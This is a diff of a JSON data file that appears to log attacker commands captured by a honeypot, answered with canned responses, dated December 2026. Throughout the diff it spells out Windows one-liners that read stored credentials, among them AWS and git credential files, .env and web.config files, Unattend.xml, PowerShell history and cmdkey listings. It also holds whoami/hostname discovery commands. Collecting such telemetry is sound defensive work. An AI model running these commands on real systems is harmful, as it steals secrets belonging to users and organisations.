@@ -3424,11 +3424,101 @@
       "answered_by": "canned"
     },
     {
+      "command": "(cmdkey /list) \u003e %TEMP%\\g8e 2\u003e %TEMP%\\g8ee \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
+      "category": "other",
+      "times_seen": 4,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-16",
+      "last_seen": "2026-12-17",
+      "answered_by": "canned"
+    },
+    {
       "command": "(echo ===FILE:C:\\inetpub\\wwwroot\\web.config=== \u0026 type \"C:\\inetpub\\wwwroot\\web.config\" 2\u003enul \u0026 echo ===FILE:C:\\Windows\\System32\\inetsrv\\config\\applicationHost.config=== \u0026 type \"C:\\Windows\\System32\\inetsrv\\config\\applicationHost.config\" 2\u003enul \u0026 echo ===FILE:C:\\inetpub\\history\\*\\applicationHost.config=== \u0026 type \"C:\\inetpub\\history\\*\\applicationHost.config\" 2\u003enul \u0026 echo ===FILE:C:\\Windows\\Panther\\Unattend.xml=== \u0026 type \"C:\\Windows\\Panther\\Unattend.xml\" 2\u003enul \u0026 echo ===FILE:C:\\Windows\\Panther\\Unattended.xml=== \u0026 type \"C:\\Windows\\Panther\\Unattended.xml\" 2\u003enul \u0026 echo ===FILE:C:\\Windows\\System32\\sysprep\\unattend.xml=== \u0026 type \"C:\\Windows\\System32\\sysprep\\unattend.xml\" 2\u003enul \u0026 echo ===FILE:C:\\Windows\\System32\\sysprep\\sysprep.xml=== \u0026 type \"C:\\Windows\\System32\\sysprep\\sysprep.xml\" 2\u003enul \u0026 echo ===FILE:C:\\unattend.xml=== \u0026 type \"C:\\unattend.xml\" 2\u003enul \u0026 echo ===FILE:C:\\Users\\*\\.aws\\credentials=== \u0026 type \"C:\\Users\\*\\.aws\\credentials\" 2\u003enul \u0026 echo ===FILE:C:\\Users\\*\\.aws\\config=== \u0026 type \"C:\\Users\\*\\.aws\\config\" 2\u003enul \u0026 echo ===FILE:C:\\Users\\*\\AppData\\Roaming\\Microsoft\\Windows\\PowerShell\\PSReadLine\\ConsoleHost_history.txt=== \u0026 type \"C:\\Users\\*\\AppData\\Roaming\\Microsoft\\Windows\\PowerShell\\PSReadLine\\ConsoleHost_history.txt\" 2\u003enul \u0026 echo ===FILE:C:\\Users\\*\\.docker\\config.json=== \u0026 type \"C:\\Users\\*\\.docker\\config.json\" 2\u003enul) \u003e %TEMP%\\kh_o\u003cid\u003e 2\u003e %TEMP%\\kh_e\u003cid\u003e \u0026 echo KH-END\u003e\u003e%TEMP%\\kh_o\u003cid\u003e",
       "category": "credential access",
       "times_seen": 4,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
+      "last_seen": "2026-12-17",
+      "answered_by": "canned"
+    },
+    {
+      "command": "(for /d %d in (C:\\Users\\*) do @type \"%d\\.aws\\credentials\" 2\u003enul) \u003e %TEMP%\\g8e 2\u003e %TEMP%\\g8ee \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
+      "category": "credential access",
+      "times_seen": 4,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-16",
+      "last_seen": "2026-12-17",
+      "answered_by": "canned"
+    },
+    {
+      "command": "(for /d %d in (C:\\Users\\*) do @type \"%d\\.git-credentials\" 2\u003enul) \u003e %TEMP%\\g8e 2\u003e %TEMP%\\g8ee \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
+      "category": "credential access",
+      "times_seen": 4,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-16",
+      "last_seen": "2026-12-17",
+      "answered_by": "canned"
+    },
+    {
+      "command": "(for /r C:\\inetpub %f in (*.config.bak *.config.old *.ini secrets.json credentials.json) do @type \"%f\") \u003e %TEMP%\\g8e 2\u003e %TEMP%\\g8ee \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
+      "category": "credential access",
+      "times_seen": 4,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-16",
+      "last_seen": "2026-12-17",
+      "answered_by": "canned"
+    },
+    {
+      "command": "(for /r C:\\inetpub %f in (*.env .env.*) do @type \"%f\") \u003e %TEMP%\\g8e 2\u003e %TEMP%\\g8ee \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
+      "category": "credential access",
+      "times_seen": 4,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-16",
+      "last_seen": "2026-12-17",
+      "answered_by": "canned"
+    },
+    {
+      "command": "(for /r C:\\inetpub %f in (appsettings*.json) do @type \"%f\") \u003e %TEMP%\\g8e 2\u003e %TEMP%\\g8ee \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
+      "category": "other",
+      "times_seen": 4,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-16",
+      "last_seen": "2026-12-17",
+      "answered_by": "canned"
+    },
+    {
+      "command": "(type %APP_POOL_CONFIG%) \u003e %TEMP%\\g8e 2\u003e %TEMP%\\g8ee \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
+      "category": "other",
+      "times_seen": 4,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-16",
+      "last_seen": "2026-12-17",
+      "answered_by": "canned"
+    },
+    {
+      "command": "(type %SystemRoot%\\System32\\config\\systemprofile\\.aws\\credentials) \u003e %TEMP%\\g8e 2\u003e %TEMP%\\g8ee \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
+      "category": "credential access",
+      "times_seen": 4,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-16",
+      "last_seen": "2026-12-17",
+      "answered_by": "canned"
+    },
+    {
+      "command": "(type %USERPROFILE%\\.aws\\credentials) \u003e %TEMP%\\g8e 2\u003e %TEMP%\\g8ee \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
+      "category": "credential access",
+      "times_seen": 4,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-16",
+      "last_seen": "2026-12-17",
+      "answered_by": "canned"
+    },
+    {
+      "command": "(whoami \u0026 hostname) \u003e %TEMP%\\g8e 2\u003e %TEMP%\\g8ee \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
+      "category": "discovery",
+      "times_seen": 4,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-16",
       "last_seen": "2026-12-17",
       "answered_by": "canned"
     },
@@ -3592,6 +3682,15 @@
       "distinct_sources": 1,
       "first_seen": "2026-12-16",
       "last_seen": "2026-12-16",
+      "answered_by": "canned"
+    },
+    {
+      "command": "(cmdkey /list) \u003e %TEMP%\\2vi 2\u003e %TEMP%\\2vie \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
+      "category": "other",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-17",
+      "last_seen": "2026-12-17",
       "answered_by": "canned"
     },
     {
@@ -3964,15 +4063,6 @@
       "answered_by": "canned"
     },
     {
-      "command": "(cmdkey /list) \u003e %TEMP%\\g8e 2\u003e %TEMP%\\g8ee \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
-      "category": "other",
-      "times_seen": 2,
-      "distinct_sources": 1,
-      "first_seen": "2026-12-16",
-      "last_seen": "2026-12-16",
-      "answered_by": "canned"
-    },
-    {
       "command": "(cmdkey /list) \u003e %TEMP%\\go1 2\u003e %TEMP%\\go1e \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
       "category": "other",
       "times_seen": 2,
@@ -4126,6 +4216,15 @@
       "answered_by": "canned"
     },
     {
+      "command": "(cmdkey /list) \u003e %TEMP%\\ogu 2\u003e %TEMP%\\ogue \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
+      "category": "other",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-17",
+      "last_seen": "2026-12-17",
+      "answered_by": "canned"
+    },
+    {
       "command": "(cmdkey /list) \u003e %TEMP%\\ox7 2\u003e %TEMP%\\ox7e \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
       "category": "other",
       "times_seen": 2,
@@ -4234,6 +4333,15 @@
       "answered_by": "canned"
     },
     {
+      "command": "(cmdkey /list) \u003e %TEMP%\\t22 2\u003e %TEMP%\\t22e \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
+      "category": "other",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-17",
+      "last_seen": "2026-12-17",
+      "answered_by": "canned"
+    },
+    {
       "command": "(cmdkey /list) \u003e %TEMP%\\tii 2\u003e %TEMP%\\tiie \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
       "category": "other",
       "times_seen": 2,
@@ -4262,6 +4370,15 @@
     },
     {
       "command": "(cmdkey /list) \u003e %TEMP%\\u5i 2\u003e %TEMP%\\u5ie \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
+      "category": "other",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-17",
+      "last_seen": "2026-12-17",
+      "answered_by": "canned"
+    },
+    {
+      "command": "(cmdkey /list) \u003e %TEMP%\\uiu 2\u003e %TEMP%\\uiue \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
       "category": "other",
       "times_seen": 2,
       "distinct_sources": 1,
@@ -4375,6 +4492,24 @@
       "distinct_sources": 1,
       "first_seen": "2026-12-16",
       "last_seen": "2026-12-16",
+      "answered_by": "canned"
+    },
+    {
+      "command": "(cmdkey /list) \u003e %TEMP%\\yu6 2\u003e %TEMP%\\yu6e \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
+      "category": "other",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-17",
+      "last_seen": "2026-12-17",
+      "answered_by": "canned"
+    },
+    {
+      "command": "(cmdkey /list) \u003e %TEMP%\\zez 2\u003e %TEMP%\\zeze \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
+      "category": "other",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-17",
+      "last_seen": "2026-12-17",
       "answered_by": "canned"
     },
     {
@@ -4573,6 +4708,15 @@
       "distinct_sources": 1,
       "first_seen": "2026-12-16",
       "last_seen": "2026-12-16",
+      "answered_by": "canned"
+    },
+    {
+      "command": "(for /d %d in (C:\\Users\\*) do @type \"%d\\.aws\\credentials\" 2\u003enul) \u003e %TEMP%\\2vi 2\u003e %TEMP%\\2vie \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
+      "category": "credential access",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-17",
+      "last_seen": "2026-12-17",
       "answered_by": "canned"
     },
     {
@@ -4954,15 +5098,6 @@
       "answered_by": "canned"
     },
     {
-      "command": "(for /d %d in (C:\\Users\\*) do @type \"%d\\.aws\\credentials\" 2\u003enul) \u003e %TEMP%\\g8e 2\u003e %TEMP%\\g8ee \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
-      "category": "credential access",
-      "times_seen": 2,
-      "distinct_sources": 1,
-      "first_seen": "2026-12-16",
-      "last_seen": "2026-12-16",
-      "answered_by": "canned"
-    },
-    {
       "command": "(for /d %d in (C:\\Users\\*) do @type \"%d\\.aws\\credentials\" 2\u003enul) \u003e %TEMP%\\go1 2\u003e %TEMP%\\go1e \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
       "category": "credential access",
       "times_seen": 2,
@@ -5116,6 +5251,15 @@
       "answered_by": "canned"
     },
     {
+      "command": "(for /d %d in (C:\\Users\\*) do @type \"%d\\.aws\\credentials\" 2\u003enul) \u003e %TEMP%\\ogu 2\u003e %TEMP%\\ogue \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
+      "category": "credential access",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-17",
+      "last_seen": "2026-12-17",
+      "answered_by": "canned"
+    },
+    {
       "command": "(for /d %d in (C:\\Users\\*) do @type \"%d\\.aws\\credentials\" 2\u003enul) \u003e %TEMP%\\ox7 2\u003e %TEMP%\\ox7e \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
       "category": "credential access",
       "times_seen": 2,
@@ -5242,6 +5386,15 @@
       "answered_by": "canned"
     },
     {
+      "command": "(for /d %d in (C:\\Users\\*) do @type \"%d\\.aws\\credentials\" 2\u003enul) \u003e %TEMP%\\t22 2\u003e %TEMP%\\t22e \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
+      "category": "credential access",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-17",
+      "last_seen": "2026-12-17",
+      "answered_by": "canned"
+    },
+    {
       "command": "(for /d %d in (C:\\Users\\*) do @type \"%d\\.aws\\credentials\" 2\u003enul) \u003e %TEMP%\\tii 2\u003e %TEMP%\\tiie \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
       "category": "credential access",
       "times_seen": 2,
@@ -5270,6 +5423,15 @@
     },
     {
       "command": "(for /d %d in (C:\\Users\\*) do @type \"%d\\.aws\\credentials\" 2\u003enul) \u003e %TEMP%\\u5i 2\u003e %TEMP%\\u5ie \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
+      "category": "credential access",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-17",
+      "last_seen": "2026-12-17",
+      "answered_by": "canned"
+    },
+    {
+      "command": "(for /d %d in (C:\\Users\\*) do @type \"%d\\.aws\\credentials\" 2\u003enul) \u003e %TEMP%\\uiu 2\u003e %TEMP%\\uiue \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
       "category": "credential access",
       "times_seen": 2,
       "distinct_sources": 1,
@@ -5386,6 +5548,24 @@
       "answered_by": "canned"
     },
     {
+      "command": "(for /d %d in (C:\\Users\\*) do @type \"%d\\.aws\\credentials\" 2\u003enul) \u003e %TEMP%\\yu6 2\u003e %TEMP%\\yu6e \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
+      "category": "credential access",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-17",
+      "last_seen": "2026-12-17",
+      "answered_by": "canned"
+    },
+    {
+      "command": "(for /d %d in (C:\\Users\\*) do @type \"%d\\.aws\\credentials\" 2\u003enul) \u003e %TEMP%\\zez 2\u003e %TEMP%\\zeze \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
+      "category": "credential access",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-17",
+      "last_seen": "2026-12-17",
+      "answered_by": "canned"
+    },
+    {
       "command": "(for /d %d in (C:\\Users\\*) do @type \"%d\\.aws\\credentials\" 2\u003enul) \u003e %TEMP%\\znd 2\u003e %TEMP%\\znde \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
       "category": "credential access",
       "times_seen": 2,
@@ -5491,6 +5671,15 @@
       "distinct_sources": 1,
       "first_seen": "2026-12-16",
       "last_seen": "2026-12-16",
+      "answered_by": "canned"
+    },
+    {
+      "command": "(for /d %d in (C:\\Users\\*) do @type \"%d\\.git-credentials\" 2\u003enul) \u003e %TEMP%\\2vi 2\u003e %TEMP%\\2vie \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
+      "category": "credential access",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-17",
+      "last_seen": "2026-12-17",
       "answered_by": "canned"
     },
     {
@@ -5872,15 +6061,6 @@
       "answered_by": "canned"
     },
     {
-      "command": "(for /d %d in (C:\\Users\\*) do @type \"%d\\.git-credentials\" 2\u003enul) \u003e %TEMP%\\g8e 2\u003e %TEMP%\\g8ee \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
-      "category": "credential access",
-      "times_seen": 2,
-      "distinct_sources": 1,
-      "first_seen": "2026-12-16",
-      "last_seen": "2026-12-16",
-      "answered_by": "canned"
-    },
-    {
       "command": "(for /d %d in (C:\\Users\\*) do @type \"%d\\.git-credentials\" 2\u003enul) \u003e %TEMP%\\go1 2\u003e %TEMP%\\go1e \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
       "category": "credential access",
       "times_seen": 2,
@@ -6034,6 +6214,15 @@
       "answered_by": "canned"
     },
     {
+      "command": "(for /d %d in (C:\\Users\\*) do @type \"%d\\.git-credentials\" 2\u003enul) \u003e %TEMP%\\ogu 2\u003e %TEMP%\\ogue \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
+      "category": "credential access",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-17",
+      "last_seen": "2026-12-17",
+      "answered_by": "canned"
+    },
+    {
       "command": "(for /d %d in (C:\\Users\\*) do @type \"%d\\.git-credentials\" 2\u003enul) \u003e %TEMP%\\ox7 2\u003e %TEMP%\\ox7e \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
       "category": "credential access",
       "times_seen": 2,
@@ -6160,6 +6349,15 @@
       "answered_by": "canned"
     },
     {
+      "command": "(for /d %d in (C:\\Users\\*) do @type \"%d\\.git-credentials\" 2\u003enul) \u003e %TEMP%\\t22 2\u003e %TEMP%\\t22e \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
+      "category": "credential access",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-17",
+      "last_seen": "2026-12-17",
+      "answered_by": "canned"
+    },
+    {
       "command": "(for /d %d in (C:\\Users\\*) do @type \"%d\\.git-credentials\" 2\u003enul) \u003e %TEMP%\\tii 2\u003e %TEMP%\\tiie \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
       "category": "credential access",
       "times_seen": 2,
@@ -6188,6 +6386,15 @@
     },
     {
       "command": "(for /d %d in (C:\\Users\\*) do @type \"%d\\.git-credentials\" 2\u003enul) \u003e %TEMP%\\u5i 2\u003e %TEMP%\\u5ie \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
+      "category": "credential access",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-17",
+      "last_seen": "2026-12-17",
+      "answered_by": "canned"
+    },
+    {
+      "command": "(for /d %d in (C:\\Users\\*) do @type \"%d\\.git-credentials\" 2\u003enul) \u003e %TEMP%\\uiu 2\u003e %TEMP%\\uiue \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
       "category": "credential access",
       "times_seen": 2,
       "distinct_sources": 1,
@@ -6304,6 +6511,24 @@
       "answered_by": "canned"
     },
     {
+      "command": "(for /d %d in (C:\\Users\\*) do @type \"%d\\.git-credentials\" 2\u003enul) \u003e %TEMP%\\yu6 2\u003e %TEMP%\\yu6e \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
+      "category": "credential access",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-17",
+      "last_seen": "2026-12-17",
+      "answered_by": "canned"
+    },
+    {
+      "command": "(for /d %d in (C:\\Users\\*) do @type \"%d\\.git-credentials\" 2\u003enul) \u003e %TEMP%\\zez 2\u003e %TEMP%\\zeze \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
+      "category": "credential access",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-17",
+      "last_seen": "2026-12-17",
+      "answered_by": "canned"
+    },
+    {
       "command": "(for /d %d in (C:\\Users\\*) do @type \"%d\\.git-credentials\" 2\u003enul) \u003e %TEMP%\\znd 2\u003e %TEMP%\\znde \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
       "category": "credential access",
       "times_seen": 2,
@@ -6391,6 +6616,15 @@
       "distinct_sources": 1,
       "first_seen": "2026-12-16",
       "last_seen": "2026-12-16",
+      "answered_by": "canned"
+    },
+    {
+      "command": "(for /r C:\\inetpub %f in (*.config.bak *.config.old *.ini secrets.json credentials.json) do @type \"%f\") \u003e %TEMP%\\2vi 2\u003e %TEMP%\\2vie \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
+      "category": "credential access",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-17",
+      "last_seen": "2026-12-17",
       "answered_by": "canned"
     },
     {
@@ -6727,15 +6961,6 @@
       "answered_by": "canned"
     },
     {
-      "command": "(for /r C:\\inetpub %f in (*.config.bak *.config.old *.ini secrets.json credentials.json) do @type \"%f\") \u003e %TEMP%\\g8e 2\u003e %TEMP%\\g8ee \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
-      "category": "credential access",
-      "times_seen": 2,
-      "distinct_sources": 1,
-      "first_seen": "2026-12-16",
-      "last_seen": "2026-12-16",
-      "answered_by": "canned"
-    },
-    {
       "command": "(for /r C:\\inetpub %f in (*.config.bak *.config.old *.ini secrets.json credentials.json) do @type \"%f\") \u003e %TEMP%\\gzs 2\u003e %TEMP%\\gzse \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
       "category": "credential access",
       "times_seen": 2,
@@ -6844,6 +7069,15 @@
       "answered_by": "canned"
     },
     {
+      "command": "(for /r C:\\inetpub %f in (*.config.bak *.config.old *.ini secrets.json credentials.json) do @type \"%f\") \u003e %TEMP%\\ogu 2\u003e %TEMP%\\ogue \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
+      "category": "credential access",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-17",
+      "last_seen": "2026-12-17",
+      "answered_by": "canned"
+    },
+    {
       "command": "(for /r C:\\inetpub %f in (*.config.bak *.config.old *.ini secrets.json credentials.json) do @type \"%f\") \u003e %TEMP%\\ox7 2\u003e %TEMP%\\ox7e \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
       "category": "credential access",
       "times_seen": 2,
@@ -6934,6 +7168,15 @@
       "answered_by": "canned"
     },
     {
+      "command": "(for /r C:\\inetpub %f in (*.config.bak *.config.old *.ini secrets.json credentials.json) do @type \"%f\") \u003e %TEMP%\\t22 2\u003e %TEMP%\\t22e \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
+      "category": "credential access",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-17",
+      "last_seen": "2026-12-17",
+      "answered_by": "canned"
+    },
+    {
       "command": "(for /r C:\\inetpub %f in (*.config.bak *.config.old *.ini secrets.json credentials.json) do @type \"%f\") \u003e %TEMP%\\tii 2\u003e %TEMP%\\tiie \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
       "category": "credential access",
       "times_seen": 2,
@@ -6962,6 +7205,15 @@
     },
     {
       "command": "(for /r C:\\inetpub %f in (*.config.bak *.config.old *.ini secrets.json credentials.json) do @type \"%f\") \u003e %TEMP%\\u5i 2\u003e %TEMP%\\u5ie \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
+      "category": "credential access",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-17",
+      "last_seen": "2026-12-17",
+      "answered_by": "canned"
+    },
+    {
+      "command": "(for /r C:\\inetpub %f in (*.config.bak *.config.old *.ini secrets.json credentials.json) do @type \"%f\") \u003e %TEMP%\\uiu 2\u003e %TEMP%\\uiue \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
       "category": "credential access",
       "times_seen": 2,
       "distinct_sources": 1,
@@ -7048,6 +7300,24 @@
       "distinct_sources": 1,
       "first_seen": "2026-12-16",
       "last_seen": "2026-12-16",
+      "answered_by": "canned"
+    },
+    {
+      "command": "(for /r C:\\inetpub %f in (*.config.bak *.config.old *.ini secrets.json credentials.json) do @type \"%f\") \u003e %TEMP%\\yu6 2\u003e %TEMP%\\yu6e \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
+      "category": "credential access",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-17",
+      "last_seen": "2026-12-17",
+      "answered_by": "canned"
+    },
+    {
+      "command": "(for /r C:\\inetpub %f in (*.config.bak *.config.old *.ini secrets.json credentials.json) do @type \"%f\") \u003e %TEMP%\\zez 2\u003e %TEMP%\\zeze \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
+      "category": "credential access",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-17",
+      "last_seen": "2026-12-17",
       "answered_by": "canned"
     },
     {
@@ -7138,6 +7408,15 @@
       "distinct_sources": 1,
       "first_seen": "2026-12-16",
       "last_seen": "2026-12-16",
+      "answered_by": "canned"
+    },
+    {
+      "command": "(for /r C:\\inetpub %f in (*.env .env.*) do @type \"%f\") \u003e %TEMP%\\2vi 2\u003e %TEMP%\\2vie \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
+      "category": "credential access",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-17",
+      "last_seen": "2026-12-17",
       "answered_by": "canned"
     },
     {
@@ -7510,15 +7789,6 @@
       "answered_by": "canned"
     },
     {
-      "command": "(for /r C:\\inetpub %f in (*.env .env.*) do @type \"%f\") \u003e %TEMP%\\g8e 2\u003e %TEMP%\\g8ee \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
-      "category": "credential access",
-      "times_seen": 2,
-      "distinct_sources": 1,
-      "first_seen": "2026-12-16",
-      "last_seen": "2026-12-16",
-      "answered_by": "canned"
-    },
-    {
       "command": "(for /r C:\\inetpub %f in (*.env .env.*) do @type \"%f\") \u003e %TEMP%\\go1 2\u003e %TEMP%\\go1e \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
       "category": "credential access",
       "times_seen": 2,
@@ -7672,6 +7942,15 @@
       "answered_by": "canned"
     },
     {
+      "command": "(for /r C:\\inetpub %f in (*.env .env.*) do @type \"%f\") \u003e %TEMP%\\ogu 2\u003e %TEMP%\\ogue \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
+      "category": "credential access",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-17",
+      "last_seen": "2026-12-17",
+      "answered_by": "canned"
+    },
+    {
       "command": "(for /r C:\\inetpub %f in (*.env .env.*) do @type \"%f\") \u003e %TEMP%\\ox7 2\u003e %TEMP%\\ox7e \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
       "category": "credential access",
       "times_seen": 2,
@@ -7780,6 +8059,15 @@
       "answered_by": "canned"
     },
     {
+      "command": "(for /r C:\\inetpub %f in (*.env .env.*) do @type \"%f\") \u003e %TEMP%\\t22 2\u003e %TEMP%\\t22e \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
+      "category": "credential access",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-17",
+      "last_seen": "2026-12-17",
+      "answered_by": "canned"
+    },
+    {
       "command": "(for /r C:\\inetpub %f in (*.env .env.*) do @type \"%f\") \u003e %TEMP%\\tii 2\u003e %TEMP%\\tiie \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
       "category": "credential access",
       "times_seen": 2,
@@ -7808,6 +8096,15 @@
     },
     {
       "command": "(for /r C:\\inetpub %f in (*.env .env.*) do @type \"%f\") \u003e %TEMP%\\u5i 2\u003e %TEMP%\\u5ie \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
+      "category": "credential access",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-17",
+      "last_seen": "2026-12-17",
+      "answered_by": "canned"
+    },
+    {
+      "command": "(for /r C:\\inetpub %f in (*.env .env.*) do @type \"%f\") \u003e %TEMP%\\uiu 2\u003e %TEMP%\\uiue \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
       "category": "credential access",
       "times_seen": 2,
       "distinct_sources": 1,
@@ -7924,6 +8221,24 @@
       "answered_by": "canned"
     },
     {
+      "command": "(for /r C:\\inetpub %f in (*.env .env.*) do @type \"%f\") \u003e %TEMP%\\yu6 2\u003e %TEMP%\\yu6e \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
+      "category": "credential access",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-17",
+      "last_seen": "2026-12-17",
+      "answered_by": "canned"
+    },
+    {
+      "command": "(for /r C:\\inetpub %f in (*.env .env.*) do @type \"%f\") \u003e %TEMP%\\zez 2\u003e %TEMP%\\zeze \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
+      "category": "credential access",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-17",
+      "last_seen": "2026-12-17",
+      "answered_by": "canned"
+    },
+    {
       "command": "(for /r C:\\inetpub %f in (*.env .env.*) do @type \"%f\") \u003e %TEMP%\\znd 2\u003e %TEMP%\\znde \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
       "category": "credential access",
       "times_seen": 2,
@@ -8020,6 +8335,15 @@
       "distinct_sources": 1,
       "first_seen": "2026-12-16",
       "last_seen": "2026-12-16",
+      "answered_by": "canned"
+    },
+    {
+      "command": "(for /r C:\\inetpub %f in (appsettings*.json) do @type \"%f\") \u003e %TEMP%\\2vi 2\u003e %TEMP%\\2vie \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
+      "category": "other",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-17",
+      "last_seen": "2026-12-17",
       "answered_by": "canned"
     },
     {
@@ -8383,15 +8707,6 @@
       "answered_by": "canned"
     },
     {
-      "command": "(for /r C:\\inetpub %f in (appsettings*.json) do @type \"%f\") \u003e %TEMP%\\g8e 2\u003e %TEMP%\\g8ee \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
-      "category": "other",
-      "times_seen": 2,
-      "distinct_sources": 1,
